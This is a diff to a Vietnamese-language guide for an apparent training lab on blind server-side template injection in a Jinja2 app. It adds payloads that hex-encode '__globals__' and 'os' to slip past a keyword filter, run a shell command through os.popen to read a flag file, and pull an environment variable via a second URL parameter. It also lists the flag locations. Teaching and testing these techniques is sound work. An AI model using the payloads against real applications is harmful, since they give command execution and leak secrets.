@@ -11,6 +11,9 @@
 
 Trong lab này, bạn sẽ đối mặt với một môi trường **Blind SSTI** thực thụ. Máy chủ sẽ không bao giờ trả về kết quả render (luôn rỗng), buộc bạn phải sử dụng lỗi hệ thống làm "kênh truyền tin" để trích xuất dữ liệu.
 
+> **Guide này là bản thao tác nhanh theo *Phase*.** Bản dẫn theo **checkpoint nhận thức (Bloom)** nằm ở `docs/CP1-Understand.md` … `CP4-Evaluate.md`. Ánh xạ:
+> Phase 1 (Fingerprint) → **CP2**; Phase 2 (Exfil) → **CP2**; Phase 3 (Bypass) → **CP3**; Remediations → **CP4**. Phần *hiểu* mô hình đe dọa (CP1) đọc trước ở `CP1-Understand.md`.
+
 ---
 
 ## Phase 1: Fingerprinting (Nhận diện mục tiêu)
@@ -69,16 +72,20 @@ Thay vì dùng dấu chấm (`.`) và chuỗi tường minh, ta dùng filter `at
 * `\x5f\x5fgl\x6fbals\x5f\x5f` = `__globals__`
 * `\x6fs` = `os`
 
-### 3. Parameter Pollution (Kỹ thuật Proxy)
-Đưa tên biến nhạy cảm vào một tham số URL khác (`&key=...`) để payload chính không chứa từ khóa bị cấm.
+Đường dẫn `/app/secret/flag_task2.txt` cũng chứa `_` → hex hóa luôn: `flag\x5ftask2.txt`.
 
-* **Payload Bypass hoàn chỉnh:**
+* **Payload Bypass (core) — đọc lại flag SSTI của Phase 2 xuyên qua bộ lọc:**
     ```text
-    {{ [].index(lipsum|attr("\x5f\x5fgl\x6fbals\x5f\x5f")|attr("get")("\x6fs")|attr("environ")|attr("get")(request.args.key)) }}&key=FLAG_TASK4
+    {{ [].index(lipsum|attr("\x5f\x5fgl\x6fbals\x5f\x5f")|attr("get")("\x6fs")|attr("p\x6fpen")("cat /app/secret/flag\x5ftask2.txt")|attr("read")()) }}
     ```
-* **Giải thích:**
-    * `lipsum|attr(...)`: Truy cập `__globals__` bằng mã Hex.
-    * `request.args.key`: Đọc chuỗi `FLAG_TASK4` từ URL. Vì filter chỉ quét tham số `content`, chuỗi này sẽ "vượt biên" an toàn.
+    * `403` với payload thô → `500` rò `FLAG{SSTI_BASIC...}` với payload ngụy trang: bộ lọc đã bị vượt.
+
+#### Bonus (tùy chọn): Parameter Pollution — đọc `FLAG_TASK4`
+Nếu giá trị nhạy cảm là **tên** có `_` (như `FLAG_TASK4`, biến môi trường runtime), tuồn nó qua tham số phụ `&key=...` để `content` tuyệt đối sạch:
+```text
+{{ [].index(lipsum|attr("\x5f\x5fgl\x6fbals\x5f\x5f")|attr("get")("\x6fs")|attr("environ")|attr("get")(request.args.key)) }}&key=FLAG_TASK4
+```
+* `request.args.key`: đọc `FLAG_TASK4` từ URL. Filter chỉ quét `content` nên tên này "vượt biên" an toàn → `500` rò `FLAG{BYPASS_F1lt3r...}`. Tự chấm: `/check/task4` (không nằm trong cổng hồi quy tự động).
 
 
 
@@ -101,6 +108,6 @@ Nếu server không trả về bất kỳ lỗi nào (chỉ trả về 500 trắ
 ---
 
 # Vị trí flag: 
-* `./secret/flag_task2.txt` trong thư mục app đâng chạy
-* `/flag_rce.txt` nằm ở root (`/`) 
-* `flag_task4` là biến môi trường của os
+* `./secret/flag_task2.txt` trong thư mục app đang chạy (task2 — SSTI)
+* `/flag_rce.txt` nằm ở root (`/`) (task3 — RCE)
+* `FLAG_TASK4` là biến môi trường của os (task4 — Bypass, **bonus tùy chọn**; không plant ra file, không nằm trong cổng hồi quy tự động)
